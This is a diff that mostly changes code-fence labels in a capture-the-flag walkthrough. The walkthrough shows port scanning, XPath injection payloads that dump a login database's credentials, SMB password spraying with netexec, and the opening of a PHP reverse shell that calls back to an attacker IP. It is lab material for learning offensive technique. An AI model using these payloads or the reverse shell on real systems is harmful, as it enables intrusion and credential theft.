@@ -34,7 +34,7 @@ nmap -sVC -p22,139,445,8080,8082 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 
 PORT     STATE SERVICE     VERSION
 22/tcp   open  ssh         OpenSSH 8.2p1 Ubuntu 4ubuntu0.13 (Ubuntu Linux; protocol 2.0)
@@ -61,7 +61,7 @@ feroxbuster -u http://$TARGET:8082 -w /usr/share/seclists/Discovery/Web-Content/
 ffuf -u http://$TARGET:8080/dev/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt -e .php,.txt,.env
 ```
 **Output**
-``` 
+```text
 .htpasswd 
 .htpasswd.env 
 .htpasswd.txt 
@@ -71,12 +71,12 @@ note.txt
 ### XPath injection on the login panel with Burp Suite Intruder
 > Capture traffic with the proxy and send to Intruder.
 > Working payloads:
-```
+```text
 username=admin%22or%201%3d1%20or%20%22%22%3d%22&password=asds&submit=Login
 username=&password=admin%22%20or%20%221%22%3d%221&submit=Login
 ```
 **Output**
-```
+```text
 Username Password<br>Tove             Jani<br>Godzilla             KONGistheKING<br>SuperMan             snyderCut<br>ArthurMorgan             DeadEye<br>
 ```
 
@@ -88,7 +88,7 @@ Username Password<br>Tove             Jani<br>Godzilla             KONGistheKING
 netexec smb 10.130.191.119 -u users.txt -p passwords.txt --continue-on-success
 ```
 **Output**
-```
+```text
 SMB         10.130.191.119  445    IP-10-130-191-119 [*] Unix - Samba (name:IP-10-130-191-119) (domain:eu-west-3.compute.internal) (signing:False) (SMBv1:None) (Null Auth:True)
 SMB         10.130.191.119  445    IP-10-130-191-119 [+] eu-west-3.compute.internal\Tove:Jani (Guest)
 SMB         10.130.191.119  445    IP-10-130-191-119 [+] eu-west-3.compute.internal\Godzilla:Jani (Guest)
@@ -104,7 +104,7 @@ SMB         10.130.191.119  445    IP-10-130-191-119 [+] eu-west-3.compute.inter
 smbmap -H  $TARGET -u 'ArthurMorgan' -p 'DeadEye'
 ```
 **Output**
-```
+```text
 SECURED :READ, WRITE  Dev
 ```
 
@@ -116,7 +116,7 @@ SECURED :READ, WRITE  Dev
 ### The share contains the same note.txt found via web fuzzing — uploading a PHP reverse shell to this share makes it accessible from the webroot
 
 **Reverse Shell**
-```
+```php
 <php
 set_time_limit(0);
 $ip = 'LHOST';  // Replace with attacker IP
@@ -156,7 +156,7 @@ groups
 sudo -l
 ```
 ### Navigate to /home — multiple user directories visible
-```
+```bash
 /home/ArthurMorgan$ ls
 ideas  user.txt
 ```
@@ -170,7 +170,7 @@ netstat -tulwn
 printenv
 ```
 **Output**
-```
+```text
 OPEN_PORT=4545
 ```
 ```bash
